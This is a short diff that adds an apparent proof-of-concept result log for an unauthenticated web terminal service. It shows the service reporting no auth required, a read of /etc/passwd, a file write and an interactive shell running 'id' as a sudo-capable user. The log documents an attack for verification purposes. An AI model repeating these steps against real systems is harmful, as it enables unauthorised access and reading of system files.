@@ -1,0 +1,6 @@
+listener=http://172.31.2.11:33260
+authRequiredStatus=200 body={"required":false,"multiUser":false}
+readPasswdStatus=200 firstLine="root:x:0:0:root:/root:/bin/bash"
+writeStatus=200 body={"success":true}
+writeMarker=WEBTUN_WRITE_725914
+shellComplete=true output="$ id; echo WEBTUN_REPRO_725914\r\nuid=1000(ubuntu) gid=1000(ubuntu) groups=1000(ubuntu),4(adm),24(cdrom),27(sudo),30(dip),105(lxd),987(docker)\r\nWEBTUN_REPRO_725914\r\n$ "
